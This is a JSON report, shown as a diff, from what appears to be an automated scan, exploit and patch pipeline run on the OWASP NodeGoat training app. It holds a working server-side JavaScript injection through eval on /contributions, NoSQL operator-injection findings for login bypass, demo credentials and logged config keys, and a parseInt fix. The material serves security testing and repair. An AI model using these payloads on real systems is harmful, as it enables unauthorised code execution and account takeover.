@@ -1,0 +1,1056 @@
+{
+ "source": "https://github.com/OWASP/NodeGoat",
+ "mode": "full",
+ "files": 50,
+ "truncated": false,
+ "candidates": 13,
+ "triaged": 11,
+ "findings": [
+  {
+   "path": {
+    "id": "POST /contributions:app/routes/contributions.js:32:0",
+    "file": "app/routes/contributions.js",
+    "route": "/contributions",
+    "method": "POST",
+    "handler_line": 28,
+    "sources": [
+     {
+      "expr": "req.body.preTax",
+      "line": 32
+     },
+     {
+      "expr": "req.body",
+      "line": 32
+     },
+     {
+      "expr": "req.body.afterTax",
+      "line": 33
+     },
+     {
+      "expr": "req.body.roth",
+      "line": 34
+     }
+    ],
+    "sink": {
+     "kind": "eval",
+     "call": "eval",
+     "line": 32,
+     "dynamic": true,
+     "file": "app/routes/contributions.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     32,
+     33,
+     34
+    ],
+    "snippet": null
+   },
+   "exploitable": true,
+   "vuln_type": "Server-Side JavaScript Injection via eval",
+   "score": 10,
+   "parsed": true,
+   "inferred": false,
+   "reason": "Untrusted req.body.preTax, afterTax, and roth are passed directly to eval without sanitization, enabling arbitrary code execution.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "GET /allocations/:userId:app/data/allocations-dao.js:78:0",
+    "file": "app/routes/allocations.js",
+    "route": "/allocations/:userId",
+    "method": "GET",
+    "handler_line": 11,
+    "sources": [
+     {
+      "expr": "req.params",
+      "line": 18
+     },
+     {
+      "expr": "req.query",
+      "line": 21
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "$where",
+     "line": 78,
+     "dynamic": true,
+     "file": "app/data/allocations-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "allocationsDAO.getByUserIdAndThreshold",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     78
+    ],
+    "snippet": null
+   },
+   "exploitable": true,
+   "vuln_type": "NoSQL injection",
+   "score": 9,
+   "parsed": true,
+   "inferred": false,
+   "reason": "threshold from req.query is interpolated directly into $where without sanitization, allowing JavaScript injection.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "GET /allocations/:userId:app/data/allocations-dao.js:86:1",
+    "file": "app/routes/allocations.js",
+    "route": "/allocations/:userId",
+    "method": "GET",
+    "handler_line": 11,
+    "sources": [
+     {
+      "expr": "req.params",
+      "line": 18
+     },
+     {
+      "expr": "req.query",
+      "line": 21
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "allocationsCol.find",
+     "line": 86,
+     "dynamic": false,
+     "file": "app/data/allocations-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "allocationsDAO.getByUserIdAndThreshold",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     86
+    ],
+    "snippet": null
+   },
+   "exploitable": true,
+   "vuln_type": "NoSQL Injection",
+   "score": 9,
+   "parsed": true,
+   "inferred": false,
+   "reason": "Untrusted threshold from req.query is interpolated into a $where JavaScript string without sanitization, enabling NoSQL injection.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "POST /login:app/data/user-dao.js:91:0",
+    "file": "app/routes/session.js",
+    "route": "/login",
+    "method": "POST",
+    "handler_line": 53,
+    "sources": [
+     {
+      "expr": "req.body",
+      "line": 57
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "usersCol.findOne",
+     "line": 91,
+     "dynamic": true,
+     "file": "app/data/user-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "userDAO.validateLogin",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     91
+    ],
+    "snippet": null
+   },
+   "exploitable": true,
+   "vuln_type": "NoSQL Injection",
+   "score": 8,
+   "parsed": true,
+   "inferred": false,
+   "reason": "Unsanitized req.body.userName passed directly to findOne; object operators like {$ne:null} can bypass authentication.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "POST /signup:app/data/user-dao.js:104:0",
+    "file": "app/routes/session.js",
+    "route": "/signup",
+    "method": "POST",
+    "handler_line": 189,
+    "sources": [
+     {
+      "expr": "req.body",
+      "line": 198
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "usersCol.findOne",
+     "line": 104,
+     "dynamic": false,
+     "file": "app/data/user-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "userDAO.getUserByUserName",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     104
+    ],
+    "snippet": null
+   },
+   "exploitable": true,
+   "vuln_type": "NoSQL injection",
+   "score": 8,
+   "parsed": true,
+   "inferred": false,
+   "reason": "req.body userName reaches findOne query unsanitized; object operators like $ne can bypass or alter lookup.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "POST /memos:app/data/memos-dao.js:23:0",
+    "file": "app/routes/memos.js",
+    "route": "/memos",
+    "method": "POST",
+    "handler_line": 11,
+    "sources": [
+     {
+      "expr": "req.body.memo",
+      "line": 13
+     },
+     {
+      "expr": "req.body",
+      "line": 13
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "memosCol.insert",
+     "line": 23,
+     "dynamic": false,
+     "file": "app/data/memos-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "memosDAO.insert",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     23
+    ],
+    "snippet": null
+   },
+   "exploitable": true,
+   "vuln_type": "NoSQL injection via unsanitized user input stored in database",
+   "score": 8,
+   "parsed": true,
+   "inferred": false,
+   "reason": "req.body.memo passed unsanitized directly to memosCol.insert; attacker-controlled object stored verbatim.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "POST /signup:app/data/user-dao.js:45:1",
+    "file": "app/routes/session.js",
+    "route": "/signup",
+    "method": "POST",
+    "handler_line": 189,
+    "sources": [
+     {
+      "expr": "req.body",
+      "line": 198
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "usersCol.insert",
+     "line": 45,
+     "dynamic": false,
+     "file": "app/data/user-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "userDAO.addUser",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     45
+    ],
+    "snippet": null
+   },
+   "exploitable": false,
+   "vuln_type": "nosql_injection",
+   "score": 2,
+   "parsed": true,
+   "inferred": false,
+   "reason": "Document keys are fixed; values are strings, so no operator injection reaches usersCol.insert.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "POST /profile:app/data/profile-dao.js:78:0",
+    "file": "app/routes/profile.js",
+    "route": "/profile",
+    "method": "POST",
+    "handler_line": 40,
+    "sources": [
+     {
+      "expr": "req.body",
+      "line": 50
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "users.update",
+     "line": 78,
+     "dynamic": false,
+     "file": "app/data/profile-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "profile.updateUser",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     78
+    ],
+    "snippet": null
+   },
+   "exploitable": false,
+   "vuln_type": "NoSQL injection",
+   "score": 2,
+   "parsed": true,
+   "inferred": false,
+   "reason": "userId is parseInt-sanitized; other inputs are values in $set, not query operators, so no injection path.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "POST /contributions:app/data/contributions-dao.js:28:3",
+    "file": "app/routes/contributions.js",
+    "route": "/contributions",
+    "method": "POST",
+    "handler_line": 28,
+    "sources": [
+     {
+      "expr": "req.body.preTax",
+      "line": 32
+     },
+     {
+      "expr": "req.body",
+      "line": 32
+     },
+     {
+      "expr": "req.body.afterTax",
+      "line": 33
+     },
+     {
+      "expr": "req.body.roth",
+      "line": 34
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "contributionsDB.update",
+     "line": 28,
+     "dynamic": false,
+     "file": "app/data/contributions-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "contributionsDAO.update",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     28
+    ],
+    "snippet": null
+   },
+   "exploitable": false,
+   "vuln_type": "nosql_injection",
+   "score": 2,
+   "parsed": true,
+   "inferred": false,
+   "reason": "Risky update query uses userId, not the listed body fields; preTax/afterTax/roth are stored as values, so no unsanitized NoSQL operator reaches the query.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "POST /benefits:app/data/benefits-dao.js:24:0",
+    "file": "app/routes/benefits.js",
+    "route": "/benefits",
+    "method": "POST",
+    "handler_line": 29,
+    "sources": [
+     {
+      "expr": "req.body",
+      "line": 33
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "usersCol.update",
+     "line": 24,
+     "dynamic": false,
+     "file": "app/data/benefits-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "benefitsDAO.updateBenefits",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     24
+    ],
+    "snippet": null
+   },
+   "exploitable": false,
+   "vuln_type": "nosql_injection",
+   "score": 2,
+   "parsed": true,
+   "inferred": false,
+   "reason": "userId is parseInt-sanitized; startDate is only stored under fixed $set, so no NoSQL operator injection reaches update.",
+   "retried": false
+  },
+  {
+   "path": {
+    "id": "POST /benefits:app/data/benefits-dao.js:16:1",
+    "file": "app/routes/benefits.js",
+    "route": "/benefits",
+    "method": "POST",
+    "handler_line": 29,
+    "sources": [
+     {
+      "expr": "req.body",
+      "line": 33
+     }
+    ],
+    "sink": {
+     "kind": "nosql",
+     "call": "usersCol.find",
+     "line": 16,
+     "dynamic": false,
+     "file": "app/data/benefits-dao.js"
+    },
+    "route_file": "app/routes/index.js",
+    "via": "benefitsDAO.getAllNonAdminUsers",
+    "confidence": "low",
+    "condition": "",
+    "lines": [
+     16
+    ],
+    "snippet": null
+   },
+   "exploitable": false,
+   "vuln_type": "nosql_injection",
+   "score": 0,
+   "parsed": true,
+   "inferred": false,
+   "reason": "Query is a static literal; req.body never reaches usersCol.find, so no injection is possible.",
+   "retried": false
+  }
+ ],
+ "exploit": {
+  "mode": "full",
+  "sandbox": {
+   "target": "nodegoat",
+   "base_url": "http://target:4000",
+   "services": [
+    "mongo"
+   ]
+  },
+  "tried": [
+   {
+    "finding_id": "POST /contributions:app/routes/contributions.js:32:0",
+    "vuln_type": "Server-Side JavaScript Injection via eval",
+    "confirmed": true,
+    "proof": "marker",
+    "attempts": [
+     {
+      "n": 1,
+      "plan": {
+       "steps": [
+        {
+         "method": "POST",
+         "path": "/login",
+         "headers": {},
+         "body": {
+          "userName": "user1",
+          "password": "User1_123"
+         },
+         "form": true
+        },
+        {
+         "method": "POST",
+         "path": "/contributions",
+         "headers": {},
+         "body": {
+          "preTax": "res.end('pp' + (7*191))",
+          "afterTax": "0",
+          "roth": "0"
+         },
+         "form": true
+        }
+       ],
+       "marker": "pp1337",
+       "explanation": "Login as user1, then POST malicious preTax to /contributions; eval executes res.end('pp' + (7*191)), returning pp1337 in the response."
+      },
+      "problem": null,
+      "target_running": true,
+      "logs": "sertedIds\":[1,2,3]}\nAllocations to insert:\n{\"userId\":1,\"stocks\":24,\"funds\":38,\"bonds\":38}\n{\"userId\":2,\"stocks\":12,\"funds\":17,\"bonds\":71}\n{\"userId\":3,\"stocks\":22,\"funds\":18,\"bonds\":60}\nallocations.insertMany\n{\"result\":{\"ok\":1,\"n\":3},\"ops\":[{\"userId\":1,\"stocks\":24,\"funds\":38,\"bonds\":38,\"_id\":\"6b21514cc4f31d0008caa885\"},{\"userId\":2,\"stocks\":12,\"funds\":17,\"bonds\":71,\"_id\":\"6b21514cc4f31d0008caa886\"},{\"userId\":3,\"stocks\":22,\"funds\":18,\"bonds\":60,\"_id\":\"6b21514cc4f31d0008caa887\"}],\"insertedCount\":3,\"insertedIds\":[\"6b21514cc4f31d0008caa885\",\"6b21514cc4f31d0008caa886\",\"6b21514cc4f31d0008caa887\"]}\nDatabase reset performed successfully\nCurrent Config:\n{\n  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nExpress http server listening on port 4000\nUpdated contributions\nCannot set headers after they are sent to the client\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\n",
+      "responses": [
+       {
+        "method": "POST",
+        "path": "/login",
+        "status": 302,
+        "location": "/dashboard",
+        "body": "Found. Redirecting to /dashboard"
+       },
+       {
+        "method": "POST",
+        "path": "/contributions",
+        "status": 200,
+        "location": null,
+        "body": "pp1337",
+        "marker_excerpt": "pp1337"
+       }
+      ],
+      "marker_found_in_steps": [
+       2
+      ]
+     }
+    ],
+    "plan": {
+     "steps": [
+      {
+       "method": "POST",
+       "path": "/login",
+       "headers": {},
+       "body": {
+        "userName": "user1",
+        "password": "User1_123"
+       },
+       "form": true
+      },
+      {
+       "method": "POST",
+       "path": "/contributions",
+       "headers": {},
+       "body": {
+        "preTax": "res.end('pp' + (7*191))",
+        "afterTax": "0",
+        "roth": "0"
+       },
+       "form": true
+      }
+     ],
+     "marker": "pp1337",
+     "explanation": "Login as user1, then POST malicious preTax to /contributions; eval executes res.end('pp' + (7*191)), returning pp1337 in the response."
+    }
+   }
+  ],
+  "proven": {
+   "finding_id": "POST /contributions:app/routes/contributions.js:32:0",
+   "vuln_type": "Server-Side JavaScript Injection via eval",
+   "confirmed": true,
+   "proof": "marker",
+   "attempts": [
+    {
+     "n": 1,
+     "plan": {
+      "steps": [
+       {
+        "method": "POST",
+        "path": "/login",
+        "headers": {},
+        "body": {
+         "userName": "user1",
+         "password": "User1_123"
+        },
+        "form": true
+       },
+       {
+        "method": "POST",
+        "path": "/contributions",
+        "headers": {},
+        "body": {
+         "preTax": "res.end('pp' + (7*191))",
+         "afterTax": "0",
+         "roth": "0"
+        },
+        "form": true
+       }
+      ],
+      "marker": "pp1337",
+      "explanation": "Login as user1, then POST malicious preTax to /contributions; eval executes res.end('pp' + (7*191)), returning pp1337 in the response."
+     },
+     "problem": null,
+     "target_running": true,
+     "logs": "sertedIds\":[1,2,3]}\nAllocations to insert:\n{\"userId\":1,\"stocks\":24,\"funds\":38,\"bonds\":38}\n{\"userId\":2,\"stocks\":12,\"funds\":17,\"bonds\":71}\n{\"userId\":3,\"stocks\":22,\"funds\":18,\"bonds\":60}\nallocations.insertMany\n{\"result\":{\"ok\":1,\"n\":3},\"ops\":[{\"userId\":1,\"stocks\":24,\"funds\":38,\"bonds\":38,\"_id\":\"6b21514cc4f31d0008caa885\"},{\"userId\":2,\"stocks\":12,\"funds\":17,\"bonds\":71,\"_id\":\"6b21514cc4f31d0008caa886\"},{\"userId\":3,\"stocks\":22,\"funds\":18,\"bonds\":60,\"_id\":\"6b21514cc4f31d0008caa887\"}],\"insertedCount\":3,\"insertedIds\":[\"6b21514cc4f31d0008caa885\",\"6b21514cc4f31d0008caa886\",\"6b21514cc4f31d0008caa887\"]}\nDatabase reset performed successfully\nCurrent Config:\n{\n  port: 4000,\n  db: 'mongodb://mongo:27017/nodegoat',\n  cookieSecret: 'session_cookie_secret_key_here',\n  cryptoKey: 'a_secure_key_for_crypto_here',\n  cryptoAlgo: 'aes256',\n  hostName: 'localhost',\n  environmentalScripts: [\n    `<script>document.write(\"<script src='http://\" + (location.host || \"localhost\").split(\":\")[0] + \":35729/livereload.js'></\" + \"script>\");</script>`\n  ],\n  zapHostName: '192.168.56.20',\n  zapPort: '8080',\n  zapApiKey: 'v9dn0balpqas1pcc281tn5ood1',\n  zapApiFeedbackSpeed: 5000\n}\nConnected to the database\nExpress http server listening on port 4000\nUpdated contributions\nCannot set headers after they are sent to the client\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\nError [ERR_HTTP_HEADERS_SENT]: Cannot set headers after they are sent to the client\n    at ServerResponse.setHeader (_http_outgoing.js:530:11)\n    at ServerResponse.header (/home/node/app/node_modules/express/lib/response.js:767:10)\n    at ServerResponse.contentType (/home/node/app/node_modules/express/lib/response.js:595:15)\n    at ServerResponse.send (/home/node/app/node_modules/express/lib/response.js:145:14)\n    at done (/home/node/app/node_modules/express/lib/response.js:1004:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:412:7\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:144:5\n    at Promise._execute (/home/node/app/node_modules/bluebird/js/release/debuggability.js:313:9)\n    at Promise._resolveFromExecutor (/home/node/app/node_modules/bluebird/js/release/promise.js:483:18)\n    at new Promise (/home/node/app/node_modules/bluebird/js/release/promise.js:79:10)\n    at promisify (/home/node/app/node_modules/consolidate/lib/consolidate.js:137:10)\n    at Function.exports.swig.render (/home/node/app/node_modules/consolidate/lib/consolidate.js:405:10)\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:165:27\n    at /home/node/app/node_modules/consolidate/lib/consolidate.js:99:5\n    at FSReqCallback.readFileAfterClose [as oncomplete] (internal/fs/read_file_context.js:63:3)\n",
+     "responses": [
+      {
+       "method": "POST",
+       "path": "/login",
+       "status": 302,
+       "location": "/dashboard",
+       "body": "Found. Redirecting to /dashboard"
+      },
+      {
+       "method": "POST",
+       "path": "/contributions",
+       "status": 200,
+       "location": null,
+       "body": "pp1337",
+       "marker_excerpt": "pp1337"
+      }
+     ],
+     "marker_found_in_steps": [
+      2
+     ]
+    }
+   ],
+   "plan": {
+    "steps": [
+     {
+      "method": "POST",
+      "path": "/login",
+      "headers": {},
+      "body": {
+       "userName": "user1",
+       "password": "User1_123"
+      },
+      "form": true
+     },
+     {
+      "method": "POST",
+      "path": "/contributions",
+      "headers": {},
+      "body": {
+       "preTax": "res.end('pp' + (7*191))",
+       "afterTax": "0",
+       "roth": "0"
+      },
+      "form": true
+     }
+    ],
+    "marker": "pp1337",
+    "explanation": "Login as user1, then POST malicious preTax to /contributions; eval executes res.end('pp' + (7*191)), returning pp1337 in the response."
+   }
+  },
+  "patch": {
+   "finding_id": "POST /contributions:app/routes/contributions.js:32:0",
+   "fixed": true,
+   "attempts": [
+    {
+     "n": 1,
+     "explanation": "Replaced eval() with parseInt() so numeric inputs are parsed as integers, preventing server-side JavaScript injection while keeping contribution updates working.",
+     "problem": "normal-use check fails on the original app",
+     "check": {
+      "steps": [
+       {
+        "method": "POST",
+        "path": "/login",
+        "headers": {},
+        "body": {
+         "userName": "user1",
+         "password": "User1_123"
+        },
+        "form": false
+       },
+       {
+        "method": "POST",
+        "path": "/contributions",
+        "headers": {},
+        "body": {
+         "preTax": "10",
+         "afterTax": "5",
+         "roth": "5"
+        },
+        "form": false
+       }
+      ],
+      "marker": "Contributions successfully updated",
+      "explanation": ""
+     },
+     "edits": [
+      {
+       "file": "app/routes/contributions.js",
+       "find": "        /*jslint evil: true */\n        // Insecure use of eval() to parse inputs\n        const preTax = eval(req.body.preTax);\n        const afterTax = eval(req.body.afterTax);\n        const roth = eval(req.body.roth);",
+       "replace": "        const preTax = parseInt(req.body.preTax);\n        const afterTax = parseInt(req.body.afterTax);\n        const roth = parseInt(req.body.roth);"
+      }
+     ],
+     "check_before": [
+      {
+       "method": "POST",
+       "path": "/login",
+       "status": 302,
+       "location": "/dashboard",
+       "body": "Found. Redirecting to /dashboard"
+      },
+      {
+       "method": "POST",
+       "path": "/contributions",
+       "status": 200,
+       "location": null,
+       "body": "<!DOCTYPE html>\n<html lang=\"en\">\n\n<head>\n    <meta charset=\"utf-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <meta name=\"description\" content=\"\">\n    <meta name=\"author\" content=\"\">\n\n    <title>OWASP Node.js Goat Project</title>\n\n    <!-- Bootstrap core CSS -->\n    <link href=\"/vendor/bootstrap/bootstrap.css\" rel=\"stylesheet\">\n\n    <!-- Add custom CSS here -->\n    <link href=\"/vendor/theme/sb-admin.css\" rel=\"stylesheet\">\n    <link rel=\"stylesheet\" href=\"/vendor/theme/font-awesome/css/font-awesome.min.css\">\n    <link rel=\"stylesheet\" href=\"/vendor/bootstrap/bootstrap-tour.css\">\n    <!--[if lt IE 9]><script src=\"/vendor/html5shiv.js\"><![endif]-->\n</head>\n\n<body>\n\n    <div id=\"wrapper\">\n\n        <!-- Sidebar -->\n        <nav class=\"navbar navbar-inverse navbar-fixed-top\" role=\"navigation\">\n            <!-- Brand and toggle get grouped for better mobile display -->\n            <div class=\"navbar-header\">\n                <button type=\"button\" class=\"navbar-toggle\" data-toggle=\"collapse\" data-target=\".navbar-ex1-collapse\">\n                    <span class=\"sr-only\">Toggle navigation</span>\n                    <span class=\"icon-bar\"></span>\n                    <span class=\"icon-bar\"></span>\n                    <span class=\"icon-bar\"></span>\n                </button>\n                <a class=\"navbar-brand\" href=\"/dashboard\">\n                    <span style=\"font-size: x-large\">\n                        <span class=\"fa fa-bullseye\"></span>Retire<b>Easy</b>\n                    </span>\n                    <span style=\"font-size: medium\">Employee Retirement Savings Management</span>\n                </a>\n            </div>\n\n            <!--  Nav Links-->\n            <div class=\"collapse navbar-collapse navbar-ex1-collapse\">\n                <!--  side nav -->\n                <ul class=\"nav navbar-nav side-nav\">\n                    \n                    <li><a id=\"dashboard-menu-link\" href=\"/\"><i class=\"fa fa-dashboard\"></i> Dashboard</a>\n       ",
+       "body_length": 9803
+      }
+     ]
+    },
+    {
+     "n": 2,
+     "explanation": "Replaced eval() with parseInt() so contribution inputs are parsed as integers, preventing server-side JavaScript injection while preserving normal numeric updates.",
+     "problem": null,
+     "check": {
+      "steps": [
+       {
+        "method": "POST",
+        "path": "/login",
+        "headers": {},
+        "body": {
+         "userName": "user1",
+         "password": "User1_123"
+        },
+        "form": false
+       },
+       {
+        "method": "POST",
+        "path": "/contributions",
+        "headers": {},
+        "body": {
+         "preTax": "10",
+         "afterTax": "5",
+         "roth": "5"
+        },
+        "form": false
+       }
+      ],
+      "marker": "Contributions updated successfully",
+      "explanation": ""
+     },
+     "edits": [
+      {
+       "file": "app/routes/contributions.js",
+       "find": "        // Insecure use of eval() to parse inputs\n        const preTax = eval(req.body.preTax);\n        const afterTax = eval(req.body.afterTax);\n        const roth = eval(req.body.roth);",
+       "replace": "        const preTax = parseInt(req.body.preTax);\n        const afterTax = parseInt(req.body.afterTax);\n        const roth = parseInt(req.body.roth);"
+      }
+     ],
+     "check_before": [
+      {
+       "method": "POST",
+       "path": "/login",
+       "status": 302,
+       "location": "/dashboard",
+       "body": "Found. Redirecting to /dashboard"
+      },
+      {
+       "method": "POST",
+       "path": "/contributions",
+       "status": 200,
+       "location": null,
+       "body": "<!DOCTYPE html>\n<html lang=\"en\">\n\n<head>\n    <meta charset=\"utf-8\">\n    <meta name=\"viewport\" content=\"width=device-width, initial-scale=1.0\">\n    <meta name=\"description\" content=\"\">\n    <meta name=\"author\" content=\"\">\n\n    <title>OWASP Node.js Goat Project</title>\n\n    <!-- Bootstrap core CSS -->\n    <link href=\"/vendor/bootstrap/bootstrap.css\" rel=\"stylesheet\">\n\n    <!-- Add custom CSS here -->\n    <link href=\"/vendor/theme/sb-admin.css\" rel=\"stylesheet\">\n    <link rel=\"stylesheet\" href=\"/vendor/theme/font-awesome/css/font-awesome.min.css\">\n    <link rel=\"stylesheet\" href=\"/vendor/bootstrap/bootstrap-tour.css\">\n    <!--[if lt IE 9]><script src=\"/vendor/html5shiv.js\"><![endif]-->\n</head>\n\n<body>\n\n    <div id=\"wrapper\">\n\n        <!-- Sidebar -->\n        <nav class=\"navbar navbar-inverse navbar-fixed-top\" role=\"navigation\">\n            <!-- Brand and toggle get grouped for better mobile display -->\n            <div class=\"navbar-header\">\n                <button type=\"button\" class=\"navbar-toggle\" data-toggle=\"collapse\" data-target=\".navbar-ex1-collapse\">\n                    <span class=\"sr-only\">Toggle navigation</span>\n                    <span class=\"icon-bar\"></span>\n                    <span class=\"icon-bar\"></span>\n                    <span class=\"icon-bar\"></span>\n                </button>\n                <a class=\"navbar-brand\" href=\"/dashboard\">\n                    <span style=\"font-size: x-large\">\n                        <span class=\"fa fa-bullseye\"></span>Retire<b>Easy</b>\n                    </span>\n                    <span style=\"font-size: medium\">Employee Retirement Savings Management</span>\n                </a>\n            </div>\n\n            <!--  Nav Links-->\n            <div class=\"collapse navbar-collapse navbar-ex1-collapse\">\n                <!--  side nav -->\n                <ul class=\"nav navbar-nav side-nav\">\n                    \n                    <li><a id=\"dashboard-menu-link\" href=\"/\"><i class=\"fa fa-dashboard\"></i> Dashboard</a>\n       ",
+       "marker_excerpt": "t alert-dismissable alert-success\">\n                    <button type=\"button\" class=\"close\" data-dismiss=\"alert\">&times;</button>\n                    Contributions updated successfully.\n                </div>\n            </div>\n        </div>\n        <!-- /.row -->\n         \n    </div>\n</div>\n\n\n<div class=\"row\">\n    <div class=\"col-",
+       "body_length": 9803
+      }
+     ],
+     "diff": "--- a/app/routes/contributions.js\n+++ b/app/routes/contributions.js\n@@ -28,10 +28,9 @@\n     this.handleContributionsUpdate = (req, res, next) => {\n \n         /*jslint evil: true */\n-        // Insecure use of eval() to parse inputs\n-        const preTax = eval(req.body.preTax);\n-        const afterTax = eval(req.body.afterTax);\n-        const roth = eval(req.body.roth);\n+        const preTax = parseInt(req.body.preTax);\n+        const afterTax = parseInt(req.body.afterTax);\n+        const roth = parseInt(req.body.roth);\n \n         /*\n         //Fix for A1 -1 SSJS Injection attacks - uses alternate method to eval\n",
